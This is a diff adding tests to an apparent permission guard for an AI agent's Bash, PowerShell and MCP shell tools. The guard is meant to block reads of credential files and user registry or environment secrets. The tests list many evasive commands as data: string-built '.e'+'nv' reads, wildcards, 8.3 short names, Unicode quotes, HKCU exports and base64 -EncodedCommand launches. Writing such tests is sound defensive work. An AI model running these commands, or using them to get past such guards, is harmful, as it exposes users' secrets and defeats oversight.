+    assert.equal(v.risk, 'high', command);
+    assert.equal(v.canAllowForRun, false, command);
+    assert.equal(v.canGrant, false, command);
+  };
+  // Readers outside the file-command list, and a command name built while it runs.
+  for (const command of [
+    "(New-Object IO.StreamReader ('.e'+'nv')).ReadToEnd()",
+    "[IO.StreamReader]::new('.e'+'nv').ReadToEnd()",
+    "findstr . ('.e'+'nv')",
+    "more ('.e'+'nv')",
+    '& ("Get-"+"Content") (\'.e\'+\'nv\')',
+    "Resolve-Path ('.e'+'nv') | Get-Content",
+    "Write-Output ('{0}env' -f '.')",
+    'Write-Output ("a","b" -join ".")',
+  ]) dynamicAsk(command);
+  // A file command with a module prefix or behind the call operator is still a file command.
+  expectDeny('PowerShell', { command: "Microsoft.PowerShell.Management\\Get-Content ('.e'+'nv')" }, c, /builds a file name/);
+  expectDeny('PowerShell', { command: "& 'Get-Content' ('.e'+'nv')" }, c, /builds a file name/);
+  expectDeny('PowerShell', { command: "Rename-Item notes.txt -NewName ('.e'+'nv')" }, c, /builds a file name/);
+  // Search patterns, filters and text to write are not paths: built ones are high risk, not refused.
+  for (const command of [
+    'Write-Output "copy $name"',
+    "New-Item -ItemType Directory -Path (Join-Path . 'out')",
+    "Select-String -Pattern ('TO'+'DO') -Path notes.txt",
+    'Set-Content -Path out.txt -Value ("a" + "b")',
+    "Get-ChildItem -Filter ('*.'+'md')",
+  ]) dynamicAsk(command);
+  // Ordinary searches keep their usual ask.
+  for (const command of ['Get-Content notes.txt | Select-String "foo$"', "Select-String -Path src\\*.ts -Pattern 'TODO\\('", "Select-String 'a(b' notes.txt"]) {
+    expectAsk('PowerShell', { command }, c);
+  }
+  for (const command of ['Get-Content -Path notes.txt -Encoding utf8', 'Copy-Item a.txt "$env:TEMP\\a.txt"']) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+  // MCP shell tools run PowerShell on Windows and get the same rule.
+  if (process.platform === 'win32') {
+    const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+    const m = ctx({ allowShell: true }, { pick });
+    const v = expectAsk('mcp__desktop-commander__start_process', { command: "findstr . ('.e'+'nv')", timeout_ms: 1000 }, m);
+    assert.equal(v.canAllowForRun, false);
+    assert.equal(v.canGrant, false);
+  }
+});
+
+test('59. a ? wildcard that can match a credential name is refused; * stays a high-risk ask', () => {
+  const c = ctx({ allowShell: true });
+  expectDeny('Bash', { command: 'cat .e?v' }, c, /wildcard/);
+  expectDeny('Bash', { command: 'cat sub/.np?rc' }, c, /wildcard/);
+  expectDeny('Bash', { command: 'cat .e[n]?' }, c, /wildcard/);
+  expectDeny('PowerShell', { command: 'Get-Content .e?v' }, c, /wildcard/);
+  expectDeny('PowerShell', { command: "Get-Content -Path '.np?rc'" }, c, /wildcard/);
+  expectDeny('Bash', { command: 'bash -c "cat .e?v"' }, c, /wildcard/);
+  // * and a ? that cannot reach a credential name stay high-risk asks; a quoted regex is not a wildcard.
+  for (const [tool, command] of [['Bash', 'cat .en*'], ['PowerShell', 'Get-Content .en*'], ['Bash', 'cat note?.txt'], ['PowerShell', 'Get-Content note?.txt']]) {
+    assert.equal(expectAsk(tool, { command }, c).risk, 'high', command);
+  }
+  for (const [tool, command] of [['Bash', "grep -E '.e?v' notes.txt"], ['PowerShell', "Select-String -Pattern '.e?v' -Path notes.txt"], ['PowerShell', "Select-String '.e?v' notes.txt"]]) {
+    expectAsk(tool, { command }, c);
+  }
+});
+
+test('60. PowerShell: only bare words, parameters and quoted literals keep the normal ask; anything else is high risk', () => {
+  const c = ctx({ allowShell: true });
+  // A method call on a string that is a file command's path is a built path.
+  expectDeny('PowerShell', { command: "gc '.eXv'.Replace('X','n')" }, c, /builds a file name/);
+  expectDeny('PowerShell', { command: "Get-Content -Path 'x.env'.Substring(1)" }, c);
+  for (const command of [
+    "Write-Output '.eXv'.Replace('X','n')",
+    "Write-Output 'notes.txt'.Length",
+    "'.eXv' -replace 'X','n' | Get-Content",
+    "gc '.eXv' -replace 'X','n'",
+    "gc '.e','nv' -join ''",
+    'Get-Content @args',
+    "Get-Content @'\nnotes.txt\n'@",
+    "& 'notes-tool' notes.txt",
+    'Get-ChildItem | Where-Object { $_.Length -gt 0 }',
+    'Get-Content -Path [n]otes.txt',
+    "[IO.File]::ReadAllText('notes.txt')",
+    "more notes.txt + '.env2'",
+  ]) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'high', command);
+    assert.equal(v.canAllowForRun, false, command);
+    assert.equal(v.canGrant, false, command);
+  }
+  // Ordinary commands keep their ask and their allowance.
+  for (const command of [
+    'Get-Content notes.txt',
+    'Get-ChildItem src',
+    "Get-Content -Path 'notes.txt' -TotalCount 5",
+    'Copy-Item a.txt "$env:TEMP\\a.txt"',
+    'git log --format="%h %s"',
+    'git commit -m "fix: handle (edge) case"',
+    'Get-ChildItem logo@2x.png',
+  ]) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+  expectAsk('PowerShell', { command: "Select-String -Path src\\*.ts -Pattern 'TODO'" }, c);
+});
+
+test('61. a short name that is not a file in the run folder, or a change to another folder, is high risk and never remembered', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const dynamicAsk = (tool: string, input: Record<string, unknown>) => {
+    const v = expectAsk(tool, input, c);
+    assert.equal(v.risk, 'high', JSON.stringify(input));
+    assert.equal(v.canAllowForRun, false, JSON.stringify(input));
+    assert.equal(v.canGrant, false, JSON.stringify(input));
+  };
+  // NPMRC~1 is not a file in the run folder: after a cd it could be any file, so it waits every time.
+  dynamicAsk('Bash', { command: 'cat NPMRC~1' });
+  dynamicAsk('PowerShell', { command: 'Get-Content NPMRC~1' });
+  // MCP shell tools keep their own risk; the command is never allowed for the run.
+  assert.equal(expectAsk('mcp__desktop-commander__start_process', { command: 'type NPMRC~1', timeout_ms: 1000 }, c).canAllowForRun, false);
+  dynamicAsk('Bash', { command: 'git diff --no-index NPMRC~1 notes.txt' });
+  // A git revision is not a file name.
+  assert.equal(expectAsk('Bash', { command: 'git show HEAD~1:src/a.ts' }, c).canAllowForRun, true);
+  // Moving the shell out of the run folder.
+  for (const command of ['cd ../../creds', 'cd ..', 'cd', 'cd ~', 'cd -', 'pushd /', 'chdir ..']) dynamicAsk('Bash', { command });
+  for (const command of ['Set-Location ..', 'Set-Location -Path C:\\', 'sl ..', 'Push-Location ..', 'cd HKLM:\\', 'Set-Location -StackName s ..']) dynamicAsk('PowerShell', { command });
+  // Moving inside the run folder keeps the normal ask.
+  for (const [tool, command] of [['Bash', 'cd src'], ['PowerShell', 'Set-Location -Path src'], ['PowerShell', 'cd src']]) {
+    const v = expectAsk(tool, { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+});
+
+test('62. MCP arguments that name a file resolve a bare 8.3 short name', () => {
+  if (process.platform !== 'win32') return;
+  const out = execFileSync('cmd', ['/c', 'dir', '/x', '/a', WIDGETS], { encoding: 'utf8' });
+  const parts = (out.split(/\r?\n/).find((l) => l.trim().endsWith(' .env')) ?? '').trim().split(/\s+/);
+  const env83 = parts.length >= 2 && /~\d/.test(parts[parts.length - 2]) ? parts[parts.length - 2] : '';
+  if (!env83) return;
+  const pick = { skills: [], mcpServers: ['fs'], reasons: {}, method: 'core' as const };
+  const c = ctx({}, { pick });
+  expectDeny('mcp__fs__read_note', { target: env83 }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { name: env83 }, c, /credential/);
+  expectDeny('mcp__fs__read_note', { options: { file: env83.toLowerCase() } }, c, /credential/);
+  // A short name of an ordinary file in the run folder, and the same text in free text, are still allowed.
+  fs.writeFileSync(path.join(WIDGETS, 'longer-file-name.txt'), 'x\n');
+  expectAllow('mcp__fs__read_note', { name: 'LONGER~1.TXT' }, c);
+  expectAllow('mcp__fs__search_notes', { query: env83 }, c);
+});
+
+test('63. reading user or machine environment variables from the registry or .NET is refused; the process environment still asks', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const why = /environment variables/;
+  for (const command of [
+    'reg query HKCU\\Environment',
+    'reg query "HKEY_CURRENT_USER\\Environment" /v SOME_TOKEN',
+    'reg query "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment"',
+    'reg export HKCU\\Environment out.reg',
+    'wmic environment get name,variablevalue',
+  ]) {
+    expectDeny('Bash', { command }, c, why);
+    expectDeny('PowerShell', { command }, c, why);
+    expectDeny('mcp__desktop-commander__start_process', { command, timeout_ms: 1000 }, c, why);
+  }
+  for (const command of [
+    'Get-ItemProperty HKCU:\\Environment',
+    'gp -Path HKCU:/Environment',
+    'Get-Item Registry::HKEY_CURRENT_USER\\Environment',
+    "Get-ChildItem 'HKLM:\\SYSTEM\\ControlSet001\\Control\\Session Manager\\Environment'",
+    'Get-ItemPropertyValue HKCU:\\Environment -Name SOME_TOKEN',
+    "[Microsoft.Win32.Registry]::CurrentUser.OpenSubKey('Environment').GetValue('SOME_TOKEN')",
+    "[Environment]::GetEnvironmentVariable('SOME_TOKEN','User')",
+    '[System.Environment]::GetEnvironmentVariable("SOME_TOKEN", "Machine")',
+    "[Environment]::GetEnvironmentVariables('User')",
+    "[Environment]::GetEnvironmentVariable('SOME_TOKEN', [EnvironmentVariableTarget]::User)",
+    "[environment]::getenvironmentvariable('SOME_TOKEN', 1)",
+    "[Environment]::GetEnvironmentVariable('SOME_TOKEN', 'Us'+'er')",
+    'Get-CimInstance Win32_Environment',
+  ]) expectDeny('PowerShell', { command }, c, why);
+  expectDeny('Bash', { command: `powershell -Command "[Environment]::GetEnvironmentVariable('SOME_TOKEN','User')"` }, c, why);
+  // The process's own environment and other registry reads keep their usual ask.
+  for (const command of ["[Environment]::GetEnvironmentVariable('PATH')", '[Environment]::GetEnvironmentVariables()', 'Get-ChildItem Env:', 'Write-Output "Environment ready"', 'reg query HKLM\\Software\\Classes\\.txt']) {
+    expectAsk('PowerShell', { command }, c);
+  }
+});
+
+test('64. Unicode quotes and dashes are read the way PowerShell reads them; other non-ASCII outside quotes is high risk', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  for (const command of [
+    'Get-Content \u2018.env\u2019',
+    'Get-Content \u201C.env\u201D',
+    'Get-Content \u201E.env\u201D',
+    'Get-Content \u201A.env\u201B',
+    'Get-Content \u2018.np\u2019\u2018mrc\u2019',
+    'Get-Content \u2014LiteralPath \u2018.env\u2019',
+    'Get-Content \u2018.e\u2019+\u2018nv\u2019',
+    'Get-Content\u00A0.env',
+  ]) expectDeny('PowerShell', { command }, c);
+  expectDeny('mcp__desktop-commander__start_process', { command: 'type \u201C.env\u201D', timeout_ms: 1000 }, c);
+  expectDeny('Bash', { command: 'powershell \u2013EncodedCommand ZwBjACAALgBlAG4AdgA=' }, c, /Encoded/);
+  // Bash reads these quotes as plain letters, and PowerShell does not read U+201F as a quote: both readings are checked.
+  expectDeny('Bash', { command: 'cat \u2018 .env \u2019' }, c);
+  expectDeny('PowerShell', { command: 'Get-Content \u201F .env \u201F' }, c);
+  // Other non-ASCII outside quotes cannot be read with confidence: high risk, never remembered.
+  for (const command of ['Get-Content caf\u00E9.txt', 'Get-Content \u201Fnotes.txt\u201F']) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'high', command);
+    assert.equal(v.canAllowForRun, false, command);
+  }
+  // Non-ASCII inside an ordinary quoted name keeps the normal ask.
+  for (const command of ['Get-Content "caf\u00E9.txt"', "Get-Content 'caf\u00E9.txt'", 'Get-Content \u201Cnotes.txt\u201D']) {
+    const v = expectAsk('PowerShell', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+});
+
+test('65. every short name outside git, and every way to change or pop the folder, is high risk and never remembered', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const dynamicAsk = (tool: string, input: Record<string, unknown>) => {
+    const v = expectAsk(tool, input, c);
+    assert.equal(v.risk, 'high', JSON.stringify(input));
+    assert.equal(v.canAllowForRun, false, JSON.stringify(input));
+    assert.equal(v.canGrant, false, JSON.stringify(input));
+  };
+  // A file in the run folder whose name has ~1 in it: after a cd the same word can name another file.
+  fs.writeFileSync(path.join(WIDGETS, 'notes~1.txt'), 'x\n');
+  dynamicAsk('Bash', { command: 'cat notes~1.txt' });
+  dynamicAsk('PowerShell', { command: 'Get-Content notes~1.txt' });
+  dynamicAsk('Bash', { command: `cat ${path.join(WIDGETS, 'notes~1.txt')}` });
+  assert.equal(expectAsk('mcp__desktop-commander__start_process', { command: 'type notes~1.txt', timeout_ms: 1000 }, c).canAllowForRun, false);
+  // Ways to change folder that were not seen before.
+  for (const command of ['builtin cd ../../creds', 'builtin cd ..', 'command -p cd ..', 'builtin -- cd ..', 'popd', 'builtin popd', 'popd +1', 'pushd +1', 'pushd -0', 'CDPATH=../.. cd src', 'OLDPWD=x HOME=y cd src']) dynamicAsk('Bash', { command });
+  for (const command of ['Pop-Location', 'popd', 'Pop-Location -StackName s']) dynamicAsk('PowerShell', { command });
+  // Allowed paths: a change inside the run folder through builtin, and git revisions, keep the normal ask.
+  for (const command of ['builtin cd src', 'git show HEAD~1', 'git log HEAD~2..HEAD']) {
+    const v = expectAsk('Bash', { command }, c);
+    assert.equal(v.risk, 'medium', command);
+    assert.equal(v.canAllowForRun, true, command);
+  }
+});
+
+test('66. reading the user registry (HKCU, HKEY_USERS) is refused in any spelling; plain machine keys still ask', () => {
+  const pick = { skills: [], mcpServers: ['desktop-commander'], reasons: {}, method: 'core' as const };
+  const c = ctx({ allowShell: true }, { pick });
+  const why = /user registry/;
+  for (const command of [
+    'reg query HKCU /s /f SOME_TOKEN',
+    'reg export HKCU hive.reg',
+    'reg query HKEY_USERS\\S-1-5-21-1-2-3-1001\\Environment',
+    'reg query HKU\\S-1-5-21-1-2-3-1001\\Software',
+    'reg.exe query HKCU\\Software\\SomeApp',
+    'C:\\Windows\\System32\\reg.exe query "HKCU\\Software"',
+    '"C:\\Windows\\System32\\reg.exe" export HKEY_CURRENT_USER\\Software x.reg',
+    'REG COMPARE HKLM\\Software\\A HKCU\\Software\\A',
+    'reg save HKU\\.DEFAULT d.hiv',
+    'reg query \\\\localhost\\HKCU\\Software',
+    'reg query %K%',
+    'cmd /c reg query HKCU',
+    'cmd /c "re"g query HKCU',
+    'r\\eg query HKCU\\Software',
+    'reg query HK\\CU\\Software',
+  ]) {
+    expectDeny('Bash', { command }, c, why);
+    expectDeny('PowerShell', { command }, c, why);
+    expectDeny('mcp__desktop-commander__start_process', { command, timeout_ms: 1000 }, c, why);
+  }
+  for (const command of [
+    'Get-ChildItem HKCU:\\Software',
+    'Get-ItemProperty -Path HKCU:\\Software\\SomeApp',
+    "Get-ChildItem 'HKU:\\'",
+    'cd HKCU:',
+    'Get-ChildItem Registry::HKEY_USERS',
+    'Get-Item Microsoft.PowerShell.Core\\Registry::HKEY_CURRENT_USER\\Software',
+    'Get-ChildItem Registry::HKCU\\Software',
+    "[Microsoft.Win32.Registry]::CurrentUser.OpenSubKey('Software')",
+    '[Microsoft.Win32.Registry]::Users.GetSubKeyNames()',
+    "[Microsoft.Win32.RegistryKey]::OpenBaseKey('CurrentUser','Default')",
+    "[Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::Users, 'Default')",
+    "[Microsoft.Win32.Registry]::GetValue('HKEY_CURRENT_USER\\Software\\SomeApp','SOME_TOKEN',$null)",
+    'New-PSDrive -Name U -PSProvider Registry -Root HKEY_USERS',
+    'Start-Process reg -ArgumentList "query HKCU /s"',
+  ]) expectDeny('PowerShell', { command }, c, why);
+  // Allowed: plain machine keys and help keep their usual ask.
+  for (const command of ['reg query HKLM\\Software\\Microsoft\\Windows\\CurrentVersion /v ProgramFilesDir', 'reg query "HKCR\\.txt"', 'reg /?']) {
+    expectAsk('Bash', { command }, c);
+    expectAsk('PowerShell', { command }, c);
+  }
+  expectAsk('PowerShell', { command: 'Get-ItemProperty HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion' }, c);
+  // A folder named reg is not the reg command.
+  assert.equal(expectAsk('Bash', { command: 'cat src/reg/export.ts' }, c).canAllowForRun, true);
+});
+
+test('67. every spelling of -EncodedCommand and -EncodedArguments is refused', () => {
+  const c = ctx({ allowShell: true });
+  const b64 = 'ZwBjACAALgBlAG4AdgA=';
+  for (const flag of ['-e', '-E', '-ec', '-EC', '-en', '-enc', '-EncodedC', '-encodedcomm', '-EncodedComman', '-EncodedCommand', '/enc', '/EncodedCommand', '--encodedcommand', '-EncodedCommand:' + b64, '-ea', '-encodeda', '-EncodedArguments']) {
+    const command = flag.includes(':') ? `powershell ${flag}` : `powershell ${flag} ${b64}`;
+    expectDeny('Bash', { command }, c, /Encoded/);
+    expectDeny('PowerShell', { command: command.replace('powershell', 'pwsh.exe') }, c, /Encoded/);
+  }
+  expectDeny('PowerShell', { command: `Start-Process powershell -ArgumentList '-enc ${b64}'` }, c, /Encoded/);
+  expectDeny('Bash', { command: `cmd /c "powershell /ec ${b64}"` }, c, /Encoded/);
+  // Other PowerShell switches keep their usual ask.
+  expectDeny('Bash', { command: `powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -ec ${b64}` }, c, /Encoded/);
+  // Other PowerShell switches, and -e or -ea inside the command PowerShell runs (-ea is -ErrorAction), keep their usual ask.
+  for (const command of ['powershell -ExecutionPolicy Bypass -File build.ps1', 'pwsh -NoProfile -Command Get-Date', 'pwsh -Command "Get-ChildItem -ea SilentlyContinue"', 'powershell -NoProfile Get-ChildItem -ea 0', "Start-Process pwsh -ArgumentList '-Command Get-ChildItem -ea 0'"]) expectAsk('Bash', { command }, c);
 });
